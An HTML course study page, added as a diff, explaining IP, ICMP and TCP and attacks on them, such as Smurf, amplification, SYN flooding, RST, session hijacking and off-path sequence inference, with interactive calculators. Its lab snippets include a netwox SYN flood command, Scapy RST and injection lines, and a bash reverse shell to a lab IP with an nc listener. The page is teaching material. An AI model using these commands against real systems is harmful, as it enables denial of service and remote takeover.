@@ -1,0 +1,172 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>IP, ICMP, TCP &amp; attacks · Network Security</title>
+<link rel="stylesheet" href="assets/css/style.css">
+<script>try{var t=JSON.parse(localStorage.getItem("nsec.theme"));if(t==="dark"||t==="light")document.documentElement.setAttribute("data-theme",t)}catch(e){}</script>
+</head>
+<body data-page="tcpip">
+<main><div class="page-grid"><nav class="toc"></nav><article class="content">
+
+<h1>IP, ICMP, TCP &amp; their attacks</h1>
+<p class="lead">L5 TCP/IP · L6 TCP/IP attacks · paper: Qian et al., collaborative TCP sequence number inference</p>
+<div class="meta-row" data-progress></div>
+<div data-practice="tcpip"></div>
+
+<h2>IP</h2>
+<ul>
+<li><b>IP</b> (Internet Protocol) is <b>connectionless</b> and <b>unreliable</b> ("best effort"): no acknowledgements; packets may be lost, reordered or duplicated. Higher layers (TCP) fix that if needed.</li>
+<li>Header fields: version, header length, total length (packet ≤ 64 KB), <b>TTL</b> (time to live, ≤ 255, decremented by every router), fragmentation info, protocol (6 TCP, 17 UDP, 1 ICMP), header checksum, <b>source</b> and <b>destination</b> address.</li>
+<li>Routers forward by destination IP using a routing table; TTL and checksum change at every hop, and <b>NAT</b> (Network Address Translation) rewrites the addresses, mapping private addresses to a public one (saves IPv4 space).</li>
+<li><b>ICANN</b> (Internet Corporation for Assigned Names and Numbers) allocates IP address blocks and top-level domains.</li>
+</ul>
+<div class="table-wrap"><table>
+<tr><th>Class</th><th>First octet</th><th>Network / host bits</th><th>Notes</th></tr>
+<tr><td>A</td><td>0–127</td><td>8 / 24</td><td>127.x = loopback</td></tr>
+<tr><td><b>B</b></td><td>128–191</td><td><b>16 / 16</b></td><td>sample exam question</td></tr>
+<tr><td>C</td><td>192–223</td><td>24 / 8</td><td></td></tr>
+<tr><td>D / E</td><td>224–239 / 240–255</td><td>none</td><td>multicast / reserved</td></tr>
+</table></div>
+<p><b>Private ranges</b> (not routed on the Internet): <code>10.0.0.0/8</code>, <code>172.16.0.0/12</code>, <code>192.168.0.0/16</code>. Broadcast: the all-ones host part (e.g. <code>192.168.1.255</code>).</p>
+<div class="lab" id="lab-ip">
+  <div class="lab-title">IP address / prefix calculator</div>
+  <div class="controls">
+    <label>IPv4 address<input type="text" id="i-ip" value="172.20.15.9"></label>
+    <label>Prefix length (/n, blank = classful)<input type="text" id="i-len" value=""></label>
+  </div>
+  <div class="output" id="i-out"></div>
+</div>
+
+<h3 class="toc-item">Why IP is insecure</h3>
+<div class="table-wrap"><table>
+<tr><th>Missing property</th><th>Consequence</th></tr>
+<tr><td>No confidentiality</td><td>Anyone on the path can read packets (eavesdropping).</td></tr>
+<tr><td>No integrity</td><td>Packets can be modified, redirected, or a man in the middle inserted.</td></tr>
+<tr><td>No source authentication</td><td><b>IP spoofing</b>: put any source address in the header; the attacker is hard to trace. Authentication based on IP address (old r-utilities <code>rlogin</code>/<code>rsh</code> trusting a host) is broken.</td></tr>
+<tr><td>No bandwidth control</td><td>Denial of service; broadcast and amplification multiply the attacker's traffic.</td></tr>
+</table></div>
+
+<h2>ICMP and its attacks</h2>
+<ul>
+<li><b>ICMP</b> (Internet Control Message Protocol): a network-layer protocol for errors and testing. <b>ping</b> = echo request (type 8) / echo reply (type 0). <b>traceroute</b> sends packets with TTL 1, 2, 3 … and reads the "time exceeded" (type 11) message from each router.</li>
+<li><b>Ping of Death</b>: a fragmented ping that reassembles to more than 65,535 bytes overflowed the reassembly buffer and crashed old systems.</li>
+<li><b>Smurf attack</b>: send an echo request to a network's <b>broadcast address</b> with the <b>source spoofed to the victim's IP</b>. Every host on that network replies to the victim.</li>
+<li><b>Amplification DDoS</b>: spoofed small requests to open DNS resolvers or NTP servers produce replies 10–1000+ times larger, all sent to the victim (Tbps attacks). Botnets such as <b>Mirai</b> (100k+ IoT devices) supply the requests.</li>
+<li>Why it is hard to stop: anti-spoofing has to be deployed nearly everywhere to work, the amplifiers belong to third parties, and blocking a protocol (DNS, NTP) causes collateral damage. Practical defences: <b>cloud scrubbing</b> services and <b>CDNs</b> (Content Distribution Networks), both costly and the CDN needs your TLS keys; collaborative defence across ISPs is hard because ISPs are competitors.</li>
+</ul>
+<div class="lab" id="lab-amp">
+  <div class="lab-title">Amplification / Smurf traffic calculator</div>
+  <div class="controls">
+    <label>Attack type<select id="am-type"><option value="smurf">Smurf (broadcast ping)</option><option value="dns">DNS open resolver</option><option value="ntp">NTP monlist</option></select></label>
+    <label>Attacker upload (Mbit/s)<input type="number" id="am-up" value="100"></label>
+    <label id="am-hosts-l">Hosts on the broadcast network<input type="number" id="am-hosts" value="200"></label>
+    <label id="am-fac-l">Amplification factor<input type="number" id="am-fac" value="50"></label>
+  </div>
+  <div class="output" id="am-out"></div>
+</div>
+<div class="callout exam"><span class="label">Sample question</span><b>Which DDoS strategies use IP spoofing: SYN flooding, Smurf, amplification?</b> <b>All of them.</b> SYN floods use random spoofed sources so the victim can't filter them; Smurf and amplification spoof the <i>victim's</i> address so that replies go to it.</div>
+
+<h2>TCP basics</h2>
+<ul>
+<li><b>TCP</b> gives a reliable, ordered, connection-oriented byte stream over IP. Header: source/destination port (16 bits each), <b>sequence number</b> (32 bits: number of the first data byte in this segment; the <b>ISN</b>, initial sequence number, in a SYN), <b>acknowledgement number</b> (32 bits: the next byte expected), header length, flags <b>SYN, FIN, ACK, RST, PSH, URG</b>, window (16 bits, flow control), checksum, urgent pointer, options.</li>
+<li><b>UDP</b> header: source port, destination port, length, checksum (8 bytes, no state).</li>
+<li>Ports: 0–1023 well known, 1024–49151 registered, 49152–65535 dynamic. 20/21 FTP, <b>22 SSH</b>, <b>23 Telnet</b>, 25 SMTP, <b>53 DNS</b>, 80 HTTP, 110 POP3, 123 NTP, 143 IMAP, 443 HTTPS.</li>
+<li><b>3-way handshake</b>: client → SYN (seq = x, random) · server → SYN+ACK (seq = y, ack = x + 1) · client → ACK (seq = x + 1, ack = y + 1). After the SYN the server keeps a half-open connection (a <b>TCB</b>, transmission control block) in its queue. States: LISTEN, <b>SYN_RECV</b> (half-open), ESTABLISHED.</li>
+<li><b>Closing</b>: A sends FIN, B ACKs (A→B closed); B sends FIN, A ACKs. <b>RST</b> kills the connection immediately.</li>
+<li><b>Port scanning</b>: try to connect to every TCP/UDP port to learn which services run. <b>Port knocking</b>: connect to closed ports in a secret order to open a hidden port; 65536<sup>k</sup> combinations for k knocks, but a recorded knock sequence can be <b>replayed</b>, so use a time-dependent sequence.</li>
+</ul>
+
+<h2>SYN flooding &amp; SYN cookies</h2>
+<ul>
+<li><b>Idea</b>: fill the server's queue of half-open connections so it cannot accept new ones. Send many SYNs and never send the final ACK.</li>
+<li>Use <b>random spoofed source IPs</b>, otherwise a firewall blocks the single source. The server's SYN+ACKs go to addresses that mostly don't exist and are dropped; if one reaches a real host, it answers RST and that TCB is freed (rare), so the queue stays full.</li>
+<li>Result (lab, <code>netwox 76</code> on Telnet): <code>netstat -tna</code> shows many <code>SYN_RECV</code> entries from random IPs; <code>top</code> shows CPU is <b>not</b> high. The machine works normally but no one can open a Telnet connection.</li>
+<li><b>SYN cookies</b>: on a SYN the server stores <b>nothing</b>. Its ISN is a keyed hash H, the <b>SYN cookie</b>: <b>5 bits</b> timestamp · <b>3 bits</b> encoded MSS (maximum segment size) · <b>24 bits</b> MAC of (server IP, client IP, server port, client port, timestamp) under a secret key. A spoofing attacker never receives H. A real client replies with ack = H + 1; the server recomputes the cookie, checks it, and only then allocates the connection.</li>
+</ul>
+<pre>sysctl -w net.ipv4.tcp_syncookies=0     # turn SYN cookies off (lab)
+netwox 76 -i 10.0.2.17 -p 23            # SYN flood the Telnet port
+netstat -tna | grep SYN_RECV            # half-open connections</pre>
+<div class="lab" id="lab-syn">
+  <div class="lab-title">SYN flood vs SYN cookies</div>
+  <div class="controls">
+    <label>Backlog queue size<input type="number" id="y-q" value="128"></label>
+    <label>Attack SYNs / s<input type="number" id="y-rate" value="200"></label>
+    <label>Half-open timeout (s)<input type="number" id="y-to" value="30"></label>
+    <label class="inline"><input type="checkbox" id="y-cookie"> SYN cookies on</label>
+  </div>
+  <div id="y-plot"></div>
+  <div class="output" id="y-out"></div>
+</div>
+<div class="lab" id="lab-cookie">
+  <div class="lab-title">SYN cookie builder</div>
+  <div class="controls">
+    <label>Client IP:port<input type="text" id="c-cli" value="10.0.2.6:51234"></label>
+    <label>Server IP:port<input type="text" id="c-srv" value="10.0.2.17:23"></label>
+    <label>Time slot (0–31)<input type="number" id="c-t" value="13" min="0" max="31"></label>
+    <label>MSS index (0–7)<input type="number" id="c-mss" value="3" min="0" max="7"></label>
+    <label>Server secret<input type="text" id="c-key" value="s3cr3t"></label>
+    <label>ACK number that arrives (hex)<input type="text" id="c-ack" value=""></label>
+  </div>
+  <div class="output" id="c-out"></div>
+</div>
+
+<h2>TCP reset attack</h2>
+<ul>
+<li><b>Goal</b>: break a TCP connection between A and B by sending a spoofed packet with the <b>RST</b> flag.</li>
+<li>Fields that must be right: source IP, destination IP, source port, destination port, and a <b>sequence number inside the receiver's window</b>. An attacker on the same network, or on the path, can <b>sniff</b> them.</li>
+<li><b>Works on SSH too</b>: SSH encrypts above the transport layer, so the TCP header is still in clear and an RST only needs the header. Only <b>network-layer</b> encryption (IPsec) hides the header and stops it.</li>
+<li>Video streaming: sequence numbers grow fast, so the lab uses <code>netwox 78</code> to answer every packet from the user's machine with an RST. Sending RSTs continuously is suspicious and may be punished.</li>
+</ul>
+
+<h2>Session hijacking &amp; spoofing</h2>
+<ul>
+<li><b>TCP session hijacking / injection</b>: spoof a packet with the right 4-tuple (IPs and ports) and the <b>next expected sequence number</b> (x + 1 if the receiver has data up to x) plus a valid ack number. Its data is then accepted as if the client sent it.</li>
+<li>If the spoofed sequence number is x + δ (δ &gt; 1), the data is buffered at position x + δ with a gap before it and has <b>no effect</b> until the gap fills (and when δ is too large it falls outside the window and is dropped).</li>
+<li>Best payload: a <b>reverse shell</b>, a shell on the server whose input and output are a TCP connection back to the attacker:</li>
+</ul>
+<pre>/bin/bash -i &gt; /dev/tcp/10.0.2.70/9090 0&lt;&amp;1 2&gt;&amp;1
+#  -i interactive · stdout (1) → TCP connection · stdin (0) from the same connection · stderr (2) → stdout
+#  attacker first runs:  nc -lv 9090
+send(IP(src=A, dst=B)/TCP(sport=pA, dport=23, flags="R", seq=s))                 # RST
+send(IP(src=A, dst=B)/TCP(sport=pA, dport=23, flags="A", seq=s, ack=a)/data)     # inject</pre>
+<div class="lab" id="lab-win">
+  <div class="lab-title">Will the spoofed segment be accepted?</div>
+  <div class="controls">
+    <label>Receiver's next expected seq (x+1)<input type="number" id="w-next" value="1000"></label>
+    <label>Receiver window (bytes)<input type="number" id="w-win" value="500"></label>
+    <label>Spoofed seq<input type="number" id="w-seq" value="1000"></label>
+    <label>Flag<select id="w-flag"><option value="R">RST</option><option value="A">ACK + data (injection)</option></select></label>
+  </div>
+  <div class="output" id="w-out"></div>
+</div>
+<ul>
+<li><b>IP spoofing under TCP</b> is more than changing the source address: you also need the right sequence numbers.</li>
+<li><b>Non-blind spoofing</b> (attacker on the same subnet): sniff the sequence/ack numbers, then spoof. With the r-utilities trick, the attacker B pretends to be trusted host A; the server S sends its replies to the real A, which would answer RST. So the attacker first floods A (<b>a DoS used to enable another attack</b>); on the same collision domain B still sees S's replies in promiscuous mode.</li>
+<li><b>Blind spoofing</b> (attacker anywhere): the replies never reach the attacker, so it must <b>guess</b> the server's ISN: M (as A) → B: SYN; B → A: SYN+ACK with ISN<sub>B</sub> (unseen); M (as A) → B: ACK = ISN<sub>B</sub> + 1. Hence ISNs must be unpredictable: not 0, not a counter, not a function of the host's own IP, not a PRG seeded with the destination IP.</li>
+</ul>
+<div class="callout tip"><span class="label">Preventing sniffing-based attacks</span>Encrypt (SSH, TLS, IPsec) · detect or prevent ARP spoofing (IDS, switch MAC filtering) · keep attackers off the subnet (a sniffer needs root on a machine there).</div>
+
+<h2>Off-path sequence number inference (Qian et al.)</h2>
+<ul>
+<li>Threat model: <b>unprivileged malware on the victim's phone</b> (no root) plus an <b>off-path attacker</b> that can spoof packets but cannot sniff.</li>
+<li>The malware reads the 4-tuple of the victim's connection with <code>netstat</code>. The attacker sends spoofed probe packets into that connection with guessed sequence numbers.</li>
+<li><b>Side channel</b>: Linux packet counters that any app can read, e.g. <code>DelayedACKLost</code>, increase when a probe's sequence number is <b>below</b> the expected value Y and not otherwise. The malware reports whether the counter moved.</li>
+<li>That one bit per probe allows a <b>binary search</b> over the 2<sup>32</sup> sequence space: about <b>32 probes, under a second</b>. Then the attacker injects data, e.g. malicious JavaScript into the first HTTP response (Facebook took 1–1.5 s to answer, enough time).</li>
+<li>Root cause: <b>shared global state</b> in the OS (counters) leaks per-connection information. Defences: use TLS everywhere; remove or isolate the counters.</li>
+</ul>
+<div class="lab" id="lab-qian">
+  <div class="lab-title">Binary search with a 1-bit side channel</div>
+  <div class="controls">
+    <label>Secret expected seq Y (0 … 2^32 − 1)<input type="number" id="q-y" value="2718281828"></label>
+    <button class="btn secondary" id="q-rand">Random Y</button>
+  </div>
+  <div class="output mono small" id="q-out" style="max-height:260px;overflow-y:auto"></div>
+</div>
+
+</article></div></main>
+<script src="assets/js/core.js"></script>
+<script src="assets/js/labs/tcpip.js"></script>
+</body>
+</html>
